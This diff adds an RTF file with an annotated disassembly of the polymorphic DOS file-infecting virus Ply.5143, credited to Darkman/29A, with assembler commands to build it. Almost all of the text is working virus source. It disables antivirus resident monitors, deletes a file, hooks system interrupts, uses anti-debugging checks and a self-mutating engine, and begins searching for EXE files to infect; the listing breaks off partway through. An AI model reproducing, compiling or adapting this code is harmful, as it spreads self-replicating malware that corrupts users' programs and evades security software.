@@ -1,0 +1,1259 @@
+{\rtf1\ansi\deff0\deftab720{\fonttbl{\f0\fswiss MS Sans Serif;}{\f1\froman\fcharset2 Symbol;}{\f2\fmodern\fprq1\fcharset238 Courier New;}{\f3\fnil Courier Neu;}}
+{\colortbl\red0\green0\blue0;\red192\green192\blue192;}
+\deflang1031\pard\plain\f2\fs16\cf1 =-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
+\par comment *
+\par \tab \tab \tab \tab Ply.5143
+\par \tab \tab \tab      Disassembly by
+\par \tab \tab \tab       Darkman/29A
+\par 
+\par   Ply.5143 is a 5143 bytes parasitic direct action EXE virus. Infects every
+\par   file in current directory, when executed, by appending the virus to the
+\par   infected file. Ply.5143 has an error handler, anti-heuristic techniques,
+\par   anti-debugging techniques, retro structures and is polymorphic in file using
+\par   its internal polymorphic engine.
+\par 
+\par   To compile Ply.5143 with Turbo Assembler v 4.0 type:
+\par     TASM /m PLY_5143.ASM
+\par     TLINK /t /x PLY_5143.OBJ
+\par *
+\par 
+\par .model tiny
+\par .code
+\par  org   100h\tab \tab \tab \tab  ; Origin of Ply.5143
+\par 
+\par code_begin:
+\par delta_offset equ     $+01h\tab \tab  ; Delta offset
+\par \tab      mov     bp,100h\tab \tab  ; BP = delta offset
+\par poly_begin:
+\par \tab      mov     ax,cs\tab \tab  ; AX = code segment
+\par \tab      nop
+\par \tab      mov     ds,ax\tab \tab  ; DS =  "      "
+\par \tab      nop
+\par \tab      mov     es,ax\tab \tab  ; ES =  "      "
+\par \tab      nop
+\par 
+\par \tab      mov     ax,100h\tab \tab  ; AX = offset of beginning of code
+\par \tab      sub     bp,ax\tab \tab  ; Subtract offset of beginning of ...
+\par \tab      nop
+\par 
+\par \tab      sti\tab \tab \tab  ; Set interrupt-enable flag
+\par \tab      nop
+\par \tab      nop
+\par \tab      cld\tab \tab \tab  ; Clear direction flag
+\par \tab      nop
+\par \tab      nop
+\par 
+\par \tab      mov     ax,2020h
+\par \tab      mov     si,(4e41h-2020h)\tab  ; Disable AutoProtect and NAVTSR
+\par \tab      add     si,ax\tab \tab  ;    "         "       "    "
+\par \tab      nop
+\par \tab      mov     di,(4e55h-2020h)\tab  ;    "         "       "    "
+\par \tab      add     di,ax\tab \tab  ;    "         "       "    "
+\par \tab      nop
+\par \tab      add     ax,(0fe02h-2020h)\tab  ;    "         "       "    "
+\par \tab      int     2fh
+\par \tab      nop
+\par 
+\par \tab      mov     ax,20e0h
+\par \tab      add     ax,(4100h-20e0h)\tab  ; Delete file
+\par \tab      lea     dx,_ncdtree\tab  ; DX = offset of _ncdtree
+\par \tab      add     dx,bp\tab \tab  ; Add delta offset
+\par \tab      nop
+\par \tab      int     21h
+\par \tab      nop
+\par 
+\par \tab      xor     ax,ax\tab \tab  ; Zero AX
+\par \tab      nop
+\par \tab      mov     ds,ax\tab \tab  ; DS = segment of interrupt table
+\par \tab      nop
+\par \tab      mov     si,(2fh*04h)\tab  ; SI = offset of interrupt vector 24h
+\par \tab      lea     di,int2f_addr\tab  ; DI = offset of int2f_addr
+\par \tab      add     di,bp\tab \tab  ; Add delta offset
+\par \tab      nop
+\par \tab      mov     cx,04h\tab \tab  ; Move four bytes to int2f_addr
+\par \tab      rep     movsb\tab \tab  ; Move interrupt vector 2fh to int...
+\par \tab      nop
+\par 
+\par \tab      mov     ax,cs\tab \tab  ; AX = code segment
+\par \tab      nop
+\par \tab      mov     ds,ax\tab \tab  ; DS =  "      "
+\par \tab      nop
+\par 
+\par \tab      mov     ax,1202h\tab \tab  ; Get interrupt address
+\par \tab      mov     dx,24h\tab \tab  ; Get interrupt address of interru...
+\par \tab      call    int2f_simula
+\par 
+\par \tab      mov     ax,cs\tab \tab  ; AX = code segment
+\par \tab      nop
+\par \tab      mov     es,ax\tab \tab  ; ES =  "      "
+\par \tab      nop
+\par 
+\par \tab      mov     ax,(24h*04h)\tab  ; AX = offset of interrupt vector 24h
+\par \tab      cmp     bx,ax\tab \tab  ; Debugging?
+\par \tab      nop
+\par \tab      je      prepare_exit\tab  ; No debugging? Jump to prepare_exit
+\par \tab      nop
+\par 
+\par \tab      mov     ax,(3501h-2020h)\tab  ; Get interrupt vector 01h
+\par \tab      add     ax,2020h
+\par \tab      call    int21_simula
+\par 
+\par \tab      lea     di,int01_off\tab  ; DI = offset of int01_off
+\par \tab      add     di,bp\tab \tab  ; Add delta offset
+\par \tab      nop
+\par \tab      mov     [di],bx\tab \tab  ; Store offset of interrupt 01h
+\par \tab      nop
+\par 
+\par \tab      mov     ax,cs\tab \tab  ; AX = code segment
+\par \tab      nop
+\par \tab      mov     es,ax\tab \tab  ; ES =  "      "
+\par \tab      nop
+\par 
+\par \tab      mov     ax,(2501h-2020h)\tab  ; Get interrupt vector 01h
+\par \tab      add     ax,2020h
+\par \tab      lea     dx,int01_virus\tab  ; DX = offset of int01_virus
+\par \tab      add     dx,bp\tab \tab  ; Add delta offset
+\par \tab      nop
+\par \tab      call    int21_simula
+\par prepare_exit:
+\par \tab      lea     si,file_header\tab  ; SI = offset of file_header
+\par \tab      add     si,bp\tab \tab  ; Add delta offset
+\par \tab      nop
+\par \tab      lea     di,instruct_ptr\tab  ; SI = offset of instruct_ptr
+\par \tab      add     di,bp\tab \tab  ; Add delta offset
+\par \tab      nop
+\par 
+\par \tab      mov     ax,[si+14h]\tab  ; AX = instruction pointer
+\par \tab      stosw\tab \tab \tab  ; Store instruction pointer
+\par \tab      nop
+\par \tab      nop
+\par \tab      mov     ax,[si+16h]\tab  ; AX = code segment
+\par \tab      stosw\tab \tab \tab  ; Store code segment
+\par \tab      nop
+\par \tab      nop
+\par \tab      mov     ax,[si+0eh]\tab  ; AX = stack segment
+\par \tab      stosw\tab \tab \tab  ; Store stack segment
+\par \tab      nop
+\par \tab      nop
+\par \tab      mov     ax,[si+10h]\tab  ; AX = stack pointer
+\par \tab      stosw\tab \tab \tab  ; Store stack pointer
+\par \tab      nop
+\par \tab      nop
+\par 
+\par \tab      lea     si,poly_begin\tab  ; SI = offset of poly_begin
+\par \tab      add     si,bp\tab \tab  ; Add delta offset
+\par \tab      nop
+\par \tab      mov     cx,(poly_end-poly_begin)/03h
+\par poly_loop:
+\par \tab      in      al,40h\tab \tab  ; AL = 8-bit random number
+\par \tab      nop
+\par \tab      and     al,00001111b\tab  ; AL = random number between zero ...
+\par \tab      nop
+\par 
+\par \tab      push    cx \tab \tab  ; Save CX at stack
+\par \tab      nop
+\par \tab      nop
+\par \tab      push    si \tab \tab  ; Save SI at stack
+\par \tab      nop
+\par \tab      nop
+\par 
+\par \tab      cmp     al,00h\tab \tab  ; Prepend a NOP to the opcode?
+\par \tab      nop
+\par \tab      jne     test_append\tab  ; Not equal? Jump to test_append
+\par \tab      nop
+\par 
+\par \tab      mov     al,[si]\tab \tab  ; AL = first byte of three-bytes b...
+\par \tab      nop
+\par \tab      cmp     al,90h\tab \tab  ; NOP (opcode 90h)?
+\par \tab      nop
+\par \tab      je      dont_poly\tab \tab  ; Equal? Jump to dont_poly
+\par \tab      nop
+\par 
+\par \tab      mov     al,[si+02h]\tab  ; AL = third byte of three-byte block
+\par \tab      cmp     al,90h\tab \tab  ; NOP (opcode 90h)
+\par \tab      nop
+\par \tab      jne     dont_poly\tab \tab  ; Not equal? Jump to dont_poly
+\par \tab      nop
+\par 
+\par \tab      mov     ax,[si]\tab \tab  ; AX = first word of three-bytes b...
+\par \tab      nop
+\par \tab      lea     bx,poly_buffer\tab  ; BX = offset of poly_buffer
+\par \tab      add     bx,bp\tab \tab  ; Add delta offset
+\par \tab      nop
+\par \tab      mov     [bx+01h],ax\tab  ; Store first word of three-bytes ...
+\par 
+\par \tab      cmp     al,0ebh\tab \tab  ; JMP imm8 (opcode 0ebh)
+\par \tab      nop
+\par \tab      je      dec_imm8\tab \tab  ; Equal? Jump to dec_imm8
+\par \tab      nop
+\par 
+\par \tab      and     al,11110000b
+\par \tab      nop
+\par \tab      cmp     al,70h\tab \tab  ; Jump on condition?
+\par \tab      nop
+\par \tab      jne     prepend_nop\tab  ; Not equal? Jump to prepend_nop
+\par \tab      nop
+\par dec_imm8:
+\par \tab      dec     byte ptr [bx+02h]\tab  ; Decrease 8-bit immediate
+\par prepend_nop:
+\par \tab      mov     al,90h\tab \tab  ; NOP (opcode 90h)
+\par \tab      nop
+\par \tab      mov     [bx],al\tab \tab  ; Prepend a NOP to the opcode
+\par \tab      nop
+\par 
+\par \tab      mov     di,si\tab \tab  ; DI = offset of current three-byt...
+\par \tab      nop
+\par \tab      mov     si,bx\tab \tab  ; SI = offset of poly_buffer
+\par \tab      nop
+\par \tab      mov     cx,03h\tab \tab  ; Move three bytes
+\par \tab      rep     movsb\tab \tab  ; Move three-bytes block to offset...
+\par \tab      nop
+\par dont_poly:
+\par \tab      jmp     test_loop
+\par test_append:
+\par \tab      cmp     al,01h\tab \tab  ; Append a NOP to the opcode?
+\par \tab      nop
+\par \tab      jne     test_create\tab  ; Not equal? Jump to test_create
+\par \tab      nop
+\par 
+\par \tab      mov     al,[si]\tab \tab  ; AL = first byte of three-bytes b...
+\par \tab      nop
+\par \tab      cmp     al,90h\tab \tab  ; NOP (opcode 90h)?
+\par \tab      nop
+\par \tab      jne     dont_poly_ \tab  ; Not equal? Jump to dont_poly_
+\par \tab      nop
+\par 
+\par \tab      mov     ax,[si+01h]\tab  ; AX = second word of three-bytes ...
+\par \tab      lea     bx,poly_buffer\tab  ; BX = offset of poly_buffer
+\par \tab      add     bx,bp\tab \tab  ; Add delta offset
+\par \tab      nop
+\par \tab      mov     [bx],ax\tab \tab  ; Store second word of three-bytes...
+\par \tab      nop
+\par 
+\par \tab      cmp     al,0ebh\tab \tab  ; JMP imm8 (opcode 0ebh)
+\par \tab      nop
+\par \tab      je      dec_imm8_\tab \tab  ; Equal? Jump to dec_imm8_
+\par \tab      nop
+\par 
+\par \tab      and     al,11110000b
+\par \tab      nop
+\par \tab      cmp     al,70h\tab \tab  ; Jump on condition?
+\par \tab      nop
+\par \tab      jne     append_nop \tab  ; Not equal? Jump to append_nop
+\par \tab      nop
+\par dec_imm8_:
+\par \tab      inc     byte ptr [bx+01h]\tab  ; Decrease 8-bit immediate
+\par append_nop:
+\par \tab      mov     al,90h\tab \tab  ; NOP (opcode 90h)
+\par \tab      nop
+\par \tab      mov     [bx+02h],al\tab  ; Append a NOP to the opcode
+\par 
+\par \tab      mov     di,si\tab \tab  ; DI = offset of current three-byt...
+\par \tab      nop
+\par \tab      mov     si,bx\tab \tab  ; SI = offset of poly_buffer
+\par \tab      nop
+\par \tab      mov     cx,03h\tab \tab  ; Move three bytes
+\par \tab      rep     movsb\tab \tab  ; Move three-bytes block to offset...
+\par \tab      nop
+\par dont_poly_:
+\par \tab      jmp     test_loop
+\par test_create:
+\par \tab      cmp     al,02h\tab \tab  ; Create a CALL imm16 to the opcode?
+\par \tab      nop
+\par \tab      jne     delete_call\tab  ; Not equal? Jump to delete_call
+\par \tab      nop
+\par 
+\par \tab      mov     ax,[si]\tab \tab  ; AX = first word of three-bytes b...
+\par \tab      nop
+\par \tab      cmp     al,90h\tab \tab  ; NOP (opcode 90h)?
+\par \tab      nop
+\par \tab      jne     create_call\tab  ; Not equal? Jump to create_call
+\par \tab      nop
+\par 
+\par \tab      mov     al,ah\tab \tab  ; AL = second byte of three-bytes ...
+\par \tab      nop
+\par create_call:
+\par \tab      cmp     al,0e9h\tab \tab  ; JMP imm16 (opcode 0e9h)
+\par \tab      nop
+\par \tab      je      call_exit\tab \tab  ; Equal? Jump to call_exit
+\par \tab      nop
+\par \tab      cmp     al,0e8h\tab \tab  ; CALL imm16 (opcode 0e8h)
+\par \tab      nop
+\par \tab      je      call_exit\tab \tab  ; Equal? Jump to call_exit
+\par \tab      nop
+\par \tab      cmp     al,0ebh\tab \tab  ; JMP imm8 (opcode 0ebh)
+\par \tab      nop
+\par \tab      je      call_exit\tab \tab  ; Equal? Jump to call_exit
+\par \tab      nop
+\par \tab      cmp     al,0c3h\tab \tab  ; RET (opcode 0c3h)
+\par \tab      nop
+\par \tab      je      call_exit\tab \tab  ; Equal? Jump to call_exit
+\par \tab      nop
+\par 
+\par \tab      and     al,11110000b
+\par \tab      nop
+\par \tab      cmp     al,70h\tab \tab  ; Jump on condition?
+\par \tab      nop
+\par \tab      je      call_exit\tab \tab  ; Equal? Jump to call_exit
+\par \tab      nop
+\par \tab      cmp     al,50h\tab \tab  ; PUSH reg16/POP reg16?
+\par \tab      nop
+\par \tab      je      call_exit\tab \tab  ; Equal? Jump to call_exit
+\par \tab      nop
+\par 
+\par \tab      call    get_poly_off
+\par 
+\par \tab      mov     cx,03h\tab \tab  ; Move three bytes
+\par \tab      rep     movsb\tab \tab  ; Move three-bytes block to offset...
+\par \tab      nop
+\par 
+\par \tab      mov     al,0c3h\tab \tab  ; RET (opcode 0c3h)
+\par \tab      nop
+\par \tab      stosb\tab \tab \tab  ; Store RET
+\par \tab      nop
+\par \tab      nop
+\par 
+\par \tab      in      al,40h\tab \tab  ; AL = 8-bit random number
+\par \tab      nop
+\par \tab      stosb\tab \tab \tab  ; Store 8-bit random number
+\par \tab      nop
+\par \tab      nop
+\par 
+\par \tab      in      al,40h\tab \tab  ; AL = 8-bit random number
+\par \tab      nop
+\par \tab      stosb\tab \tab \tab  ; Store 8-bit random number
+\par \tab      nop
+\par \tab      nop
+\par 
+\par \tab      mov     al,0e8h\tab \tab  ; CALL imm16 (opcode 0e8h)
+\par \tab      nop
+\par \tab      lea     bx,poly_buffer\tab  ; BX = offset of poly_buffer
+\par \tab      add     bx,bp\tab \tab  ; Add delta offset
+\par \tab      nop
+\par \tab      mov     [bx],al\tab \tab  ; Create a CALL imm16 to the opcode
+\par \tab      nop
+\par 
+\par \tab      mov     ax,di\tab \tab  ; AX = random offset of polymorphi...
+\par \tab      nop
+\par \tab      sub     ax,si\tab \tab  ; Subtract offset of current three...
+\par \tab      nop
+\par \tab      sub     ax,06h\tab \tab  ; Subtract size of six-bytes block
+\par \tab      mov     [bx+01h],ax\tab  ; Store 16-bit immediate
+\par 
+\par \tab      mov     di,si\tab \tab  ; SI = offset of current three-byt...
+\par \tab      nop
+\par \tab      mov     ax,03h\tab \tab  ; AX = size of opcode CALL imm16
+\par \tab      sub     di,ax\tab \tab  ; Subtract size of opcode CALL imm...
+\par \tab      nop
+\par \tab      mov     si,bx\tab \tab  ; SI = offset of poly_buffer
+\par \tab      nop
+\par \tab      mov     cx,03h\tab \tab  ; Move three bytes
+\par \tab      rep     movsb\tab \tab  ; Move three-bytes block to offset...
+\par \tab      nop
+\par call_exit:
+\par \tab      jmp     test_loop
+\par delete_call:
+\par \tab      cmp     al,03h\tab \tab  ; Delete previously created CALL i...
+\par \tab      nop
+\par \tab      jne     test_create_\tab  ; Not equal? Jump to test_create_
+\par \tab      nop
+\par 
+\par \tab      mov     al,[si]\tab \tab  ; AL = first byte of three-bytes b...
+\par \tab      nop
+\par \tab      cmp     al,0e8h\tab \tab  ; CALL imm16 (opcode 0e8h)?
+\par \tab      nop
+\par \tab      jne     call_exit_ \tab  ; Not equal? Jump to call_exit_
+\par \tab      nop
+\par 
+\par \tab      mov     ax,[si+01h]\tab  ; AX = 16-bit immediate
+\par \tab      add     ax,03h\tab \tab  ; Add size of opcode CALL imm16
+\par 
+\par \tab      mov     di,si\tab \tab  ; DI = offset of current three-byt...
+\par \tab      nop
+\par \tab      add     si,ax\tab \tab  ; Add 16-bit immediate
+\par \tab      nop
+\par \tab      lea     bx,poly_blocks\tab  ; BX = offset of poly_blocks
+\par \tab      add     bx,bp\tab \tab  ; Add delta offset
+\par \tab      nop
+\par \tab      cmp     si,bx\tab \tab  ; 16-bit immediate within polymorp...
+\par \tab      nop
+\par \tab      jb      call_exit_ \tab  ; Below? Jump to call_exit_
+\par \tab      nop
+\par 
+\par \tab      mov     cx,03h\tab \tab  ; Move three bytes
+\par \tab      rep     movsb\tab \tab  ; Move three-bytes block to offset...
+\par \tab      nop
+\par 
+\par \tab      mov     al,90h\tab \tab  ; NOP (opcode 90h)
+\par \tab      nop
+\par \tab      mov     ah,al\tab \tab  ; NOP; NOP (opcode 90h,90h)
+\par \tab      nop
+\par \tab      mov     [si-03h],ax\tab  ; Store NOP; NOP
+\par 
+\par \tab      in      al,40h\tab \tab  ; AL = 8-bit random number
+\par \tab      nop
+\par \tab      mov     [si-01h],al\tab  ; Store 8-bit random number
+\par 
+\par \tab      in      al,40h\tab \tab  ; AL = 8-bit random number
+\par \tab      nop
+\par \tab      mov     [si],al\tab \tab  ; Store 8-bit random number
+\par \tab      nop
+\par call_exit_:
+\par \tab      jmp     test_loop
+\par test_create_:
+\par \tab      cmp     al,04h\tab \tab  ; Create a JMP imm16 to the opcode?
+\par \tab      nop
+\par \tab      jne     delete_jmp \tab  ; Not equal? Jump to delete_jmp
+\par \tab      nop
+\par 
+\par \tab      mov     ax,[si]\tab \tab  ; AX = first word of three-bytes b...
+\par \tab      nop
+\par \tab      cmp     al,90h\tab \tab  ; NOP (opcode 90h)?
+\par \tab      nop
+\par \tab      jne     create_jmp \tab  ; Not equal? Jump to create_jmp
+\par \tab      nop
+\par 
+\par \tab      mov     al,ah\tab \tab  ; AL = second byte of three-bytes ...
+\par \tab      nop
+\par create_jmp:
+\par \tab      cmp     al,0e9h\tab \tab  ; JMP imm16 (opcode 0e9h)?
+\par \tab      nop
+\par \tab      je      jmp_exit\tab \tab  ; Equal? Jump to jmp_exit
+\par \tab      nop
+\par \tab      cmp     al,0e8h\tab \tab  ; CALL imm16 (opcode 0e8h)
+\par \tab      nop
+\par \tab      je      jmp_exit\tab \tab  ; Equal? Jump to jmp_exit
+\par \tab      nop
+\par \tab      cmp     al,0ebh\tab \tab  ; JMP imm8 (opcode 0ebh)
+\par \tab      nop
+\par \tab      je      jmp_exit\tab \tab  ; Equal? Jump to jmp_exit
+\par \tab      nop
+\par 
+\par \tab      and     al,11110000b
+\par \tab      nop
+\par \tab      cmp     al,70h\tab \tab  ; Jump on condition?
+\par \tab      nop
+\par \tab      je      jmp_exit\tab \tab  ; Equal? Jump to jmp_exit
+\par \tab      nop
+\par 
+\par \tab      call    get_poly_off
+\par 
+\par \tab      mov     cx,03h\tab \tab  ; Move three bytes
+\par \tab      rep     movsb\tab \tab  ; Move three-bytes block to offset...
+\par \tab      nop
+\par 
+\par \tab      mov     al,0e9h\tab \tab  ; JMP imm16 (opcode 0e9h)
+\par \tab      nop
+\par \tab      stosb\tab \tab \tab  ; Store JMP imm16
+\par \tab      nop
+\par \tab      nop
+\par 
+\par \tab      mov     ax,di\tab \tab  ; AX = random offset of polymorphi...
+\par \tab      nop
+\par \tab      sub     ax,si\tab \tab  ; Subtract offset of current three...
+\par \tab      nop
+\par \tab      neg     ax \tab \tab  ; Negate AX
+\par \tab      nop
+\par \tab      sub     ax,02h\tab \tab  ; Subtract two from 16-bit immediate
+\par \tab      stosw\tab \tab \tab  ; Store 16-bit immediate
+\par \tab      nop
+\par \tab      nop
+\par 
+\par \tab      mov     al,0e9h\tab \tab  ; JMP imm16 (opcode 0e9h)
+\par \tab      nop
+\par \tab      lea     bx,poly_buffer\tab  ; BX = offset of poly_buffer
+\par \tab      add     bx,bp\tab \tab  ; Add delta offset
+\par \tab      nop
+\par \tab      mov     [bx],al\tab \tab  ; Create a JMP imm16 to the opcode
+\par \tab      nop
+\par 
+\par \tab      mov     ax,di\tab \tab  ; AX = random offset of polymorphi...
+\par \tab      nop
+\par \tab      sub     ax,si\tab \tab  ; Subtract offset of current three...
+\par \tab      nop
+\par \tab      sub     ax,06h\tab \tab  ; Subtract size of six-bytes block
+\par \tab      mov     [bx+01h],ax\tab  ; Store 16-bit immediate
+\par 
+\par \tab      mov     di,si\tab \tab  ; SI = offset of current three-byt...
+\par \tab      nop
+\par \tab      mov     ax,03h\tab \tab  ; AX = size of opcode CALL imm16
+\par \tab      sub     di,ax\tab \tab  ; Subtract size of opcode CALL imm...
+\par \tab      nop
+\par \tab      mov     si,bx\tab \tab  ; SI = offset of poly_buffer
+\par \tab      nop
+\par \tab      mov     cx,03h\tab \tab  ; Move three bytes
+\par \tab      rep     movsb\tab \tab  ; Move three-bytes block to offset...
+\par \tab      nop
+\par jmp_exit:
+\par \tab      jmp     test_loop
+\par \tab      nop
+\par 
+\par \tab      nop
+\par delete_jmp:
+\par \tab      cmp     al,05h\tab \tab  ; Delete previously created JMP im...
+\par \tab      nop
+\par \tab      jne     test_loop\tab \tab  ; Not equal? Jump to test_loop
+\par \tab      nop
+\par 
+\par \tab      mov     al,[si]\tab \tab  ; AL = first byte of three-bytes b...
+\par \tab      nop
+\par \tab      cmp     al,0e9h\tab \tab  ; JMP imm16 (opcode 0e9h)?
+\par \tab      nop
+\par \tab      jne     jmp_exit_\tab \tab  ; Not equal? Jump to jmp_exit_
+\par \tab      nop
+\par 
+\par \tab      mov     ax,[si+01h]\tab  ; AX = 16-bit immediate
+\par \tab      add     ax,03h\tab \tab  ; Add size of opcode CALL imm16
+\par 
+\par \tab      mov     di,si\tab \tab  ; DI = offset of current three-byt...
+\par \tab      nop
+\par \tab      add     si,ax\tab \tab  ; Add 16-bit immediate
+\par \tab      nop
+\par \tab      lea     bx,poly_blocks\tab  ; BX = offset of poly_blocks
+\par \tab      add     bx,bp\tab \tab  ; Add delta offset
+\par \tab      nop
+\par \tab      cmp     si,bx\tab \tab  ; 16-bit immediate within polymorp...
+\par \tab      nop
+\par \tab      jb      jmp_exit_\tab \tab  ; Below? Jump to jmp_exit_
+\par \tab      nop
+\par 
+\par \tab      mov     cx,03h\tab \tab  ; Move three bytes
+\par \tab      rep     movsb\tab \tab  ; Move three-bytes block to offset...
+\par \tab      nop
+\par 
+\par \tab      mov     al,90h\tab \tab  ; NOP (opcode 90h)
+\par \tab      nop
+\par \tab      mov     ah,al\tab \tab  ; NOP; NOP (opcode 90h,90h)
+\par \tab      nop
+\par \tab      mov     [si-03h],ax\tab  ; Store NOP; NOP
+\par 
+\par \tab      in      al,40h\tab \tab  ; AL = 8-bit random number
+\par \tab      nop
+\par \tab      mov     [si-01h],al\tab  ; Store 8-bit random number
+\par 
+\par \tab      in      al,40h\tab \tab  ; AL = 8-bit random number
+\par \tab      nop
+\par \tab      mov     [si],al\tab \tab  ; Store 8-bit random number
+\par \tab      nop
+\par jmp_exit_:
+\par \tab      jmp     test_loop
+\par \tab      nop
+\par 
+\par \tab      nop
+\par test_loop:
+\par \tab      pop     si \tab \tab  ; Load SI from stack
+\par \tab      nop
+\par \tab      nop
+\par \tab      pop     cx \tab \tab  ; Load CX from stack
+\par \tab      nop
+\par \tab      nop
+\par 
+\par \tab      mov     ax,03h\tab \tab  ; AX = size of block
+\par \tab      add     si,ax\tab \tab  ; SI = offset of next three-byte b...
+\par \tab      nop
+\par 
+\par \tab      dec     cx \tab \tab  ; Decrease CX
+\par \tab      nop
+\par \tab      nop
+\par \tab      jz      poly_exit\tab \tab  ; Zero? Jump to poly_exit
+\par \tab      nop
+\par 
+\par \tab      jmp     poly_loop
+\par poly_exit:
+\par \tab      jmp     set_dta_addr
+\par \tab      nop
+\par 
+\par \tab      nop
+\par 
+\par get_poly_off proc    near\tab \tab  ; Get random offset of polymorphic...
+\par \tab      in      al,40h\tab \tab  ; AL = 8-bit random number
+\par \tab      nop
+\par \tab      mov     ah,al\tab \tab  ; AH =   "     "      "
+\par \tab      nop
+\par \tab      in      al,40h\tab \tab  ; AL = 8-bit random number
+\par \tab      nop
+\par \tab      mov     di,ax\tab \tab  ; DI = 16-bit random number
+\par \tab      nop
+\par \tab      mov     ax,(poly_end-poly_begin)/03h
+\par get_rnd_num:
+\par \tab      sub     di,ax\tab \tab  ; Subtract number of polymorphic b...
+\par \tab      nop
+\par \tab      cmp     di,ax\tab \tab  ; Too large a 16-bit random number?
+\par \tab      nop
+\par \tab      jae     get_rnd_num\tab  ; Above or equal? Jump to get_rnd_num
+\par \tab      nop
+\par 
+\par \tab      mov     ax,di\tab \tab  ; AX = 16-bit random number within...
+\par \tab      nop
+\par 
+\par \tab      add     di,ax\tab \tab  ; Add number of polymorphic blocks
+\par \tab      nop
+\par \tab      add     di,ax\tab \tab  ;  "    "    "       "        "
+\par \tab      nop
+\par \tab      add     di,ax\tab \tab  ;  "    "    "       "        "
+\par \tab      nop
+\par \tab      add     di,ax\tab \tab  ;  "    "    "       "        "
+\par \tab      nop
+\par \tab      add     di,ax\tab \tab  ;  "    "    "       "        "
+\par \tab      nop
+\par 
+\par \tab      lea     ax,poly_blocks\tab  ; AX = offset of poly_blocks
+\par \tab      add     di,ax\tab \tab  ; Add offset of poly_blocks to ran...
+\par \tab      nop
+\par \tab      add     di,bp\tab \tab  ; Add delta offset
+\par \tab      nop
+\par 
+\par \tab      mov     al,90h\tab \tab  ; NOP (opcode 90h)
+\par \tab      nop
+\par \tab      mov     ah,al\tab \tab  ; NOP; NOP (opcode 90h,90h)
+\par \tab      nop
+\par \tab      cmp     [di],ax\tab \tab  ; Offset already in use?
+\par \tab      nop
+\par \tab      jne     get_poly_off\tab  ; Not equal? Jump to get_poly_off
+\par \tab      nop
+\par 
+\par \tab      ret\tab \tab \tab  ; Return!
+\par \tab      nop
+\par \tab      nop
+\par \tab      endp
+\par set_dta_addr:
+\par \tab      mov     ah,2fh\tab \tab  ; Get disk transfer area address
+\par \tab      nop
+\par \tab      int     21h
+\par \tab      nop
+\par \tab      push    bx \tab \tab  ; Save BX at stack
+\par \tab      nop
+\par \tab      nop
+\par \tab      mov     ax,es\tab \tab  ; ES = segment of disk transfer area
+\par \tab      nop
+\par \tab      push    ax \tab \tab  ; Save AX at stack
+\par \tab      nop
+\par \tab      nop
+\par 
+\par \tab      mov     ax,cs\tab \tab  ; AX = code segment
+\par \tab      nop
+\par \tab      mov     es,ax\tab \tab  ; ES =  "      "
+\par \tab      nop
+\par 
+\par \tab      mov     ah,1ah\tab \tab  ; Set disk transfer area address
+\par \tab      nop
+\par \tab      lea     dx,dta\tab \tab  ; DX = offset of dta
+\par \tab      add     dx,bp\tab \tab  ; Add delta offset
+\par \tab      nop
+\par \tab      mov     di,dx\tab \tab  ; DI = offset of dta
+\par \tab      nop
+\par \tab      int     21h
+\par \tab      nop
+\par 
+\par \tab      mov     ax,3524h\tab \tab  ; Get interrupt vector 24h
+\par \tab      int     21h
+\par \tab      nop
+\par \tab      push    bx \tab \tab  ; Save BX at stack
+\par \tab      nop
+\par \tab      nop
+\par \tab      mov     ax,es\tab \tab  ; ES = segment of interrupt 24h
+\par \tab      nop
+\par \tab      push    ax \tab \tab  ; Save AX at stack
+\par \tab      nop
+\par \tab      nop
+\par 
+\par \tab      mov     ax,cs\tab \tab  ; AX = code segment
+\par \tab      nop
+\par \tab      mov     es,ax\tab \tab  ; ES =  "      "
+\par \tab      nop
+\par 
+\par \tab      mov     ax,2524h\tab \tab  ; Get interrupt vector 24h
+\par \tab      lea     dx,int24_virus\tab  ; DX = offset of int24_virus
+\par \tab      add     dx,bp\tab \tab  ; Add delta offset
+\par \tab      nop
+\par \tab      int     21h
+\par \tab      nop
+\par 
+\par \tab      xor     ax,ax\tab \tab  ; Zero AX
+\par \tab      nop
+\par \tab      mov     ds,ax\tab \tab  ; DS = segment of interrupt table
+\par \tab      nop
+\par \tab      mov     si,(2ah*04h)\tab  ; SI = offset of interrupt vector 2ah
+\par \tab      lodsw\tab \tab \tab  ; AX = offset of interrupt 2ah
+\par \tab      nop
+\par \tab      nop
+\par \tab      push    ax \tab \tab  ; Save AX at stack
+\par \tab      nop
+\par \tab      nop
+\par \tab      lodsw\tab \tab \tab  ; AX = segment of interrupt 2ah
+\par \tab      nop
+\par \tab      nop
+\par \tab      push    ax \tab \tab  ; Save AX at stack
+\par \tab      nop
+\par \tab      nop
+\par \tab      lea     ax,int2a_virus\tab  ; AX = offset of int2a_virus
+\par \tab      add     ax,bp\tab \tab  ; Add delta offset
+\par \tab      nop
+\par \tab      mov     [si-04h],ax\tab  ; Set interrupt offset 2ah
+\par \tab      mov     ax,cs\tab \tab  ; AX = code segment
+\par \tab      nop
+\par \tab      mov     [si-02h],ax\tab  ; Set interrupt segment 2ah
+\par 
+\par \tab      mov     ax,cs\tab \tab  ; AX = code segment
+\par \tab      nop
+\par \tab      mov     ds,ax\tab \tab  ; DS =  "      "
+\par \tab      nop
+\par 
+\par \tab      mov     ax,(4e00h-2020h)\tab  ; Find first matching file
+\par \tab      add     ax,2020h
+\par \tab      mov     cx,0000000000000111b
+\par \tab      lea     dx,file_specifi\tab  ; DX = offset of file_specifi
+\par \tab      add     dx,bp\tab \tab  ; Add delta offset
+\par \tab      nop
+\par 
+\par \tab      mov     bx,dx\tab \tab  ; BX = offset of file_specifi
+\par \tab      nop
+\par \tab      mov     al,'E'
+\par \tab      nop
+\par \tab      mov     [bx+02h],al\tab  ; Correct the file specification
+\par 
+\par \tab      jmp     find_first
+\par \tab      nop
+\par 
+\par \tab      nop
+\par find_next:
+\par \tab      mov     ax,(4f00h-2020h)\tab  ; Find next matching file
+\par \tab      add     ax,2020h
+\par find_first:
+\par \tab      int     21h
+\par \tab      nop
+\par \tab      jnc     examine_name\tab  ; No error? Jump to examine_name
+\par \tab      nop
+\par 
+\par \tab      xor     ax,ax\tab \tab  ; Zero AX
+\par \tab      nop
+\par \tab      mov     es,ax\tab \tab  ; ES = segment of interrupt table
+\par \tab      nop
+\par \tab      mov     di,(2ah*04h)\tab  ; DI = offset of interrupt vector 2ah
+\par \tab      pop     bx \tab \tab  ; Load BX from stack
+\par \tab      nop\
+\
+\tab      nop
+\par \tab      pop     ax \tab \tab  ; Load AX from stack
+\par \tab      nop
+\par \tab      nop
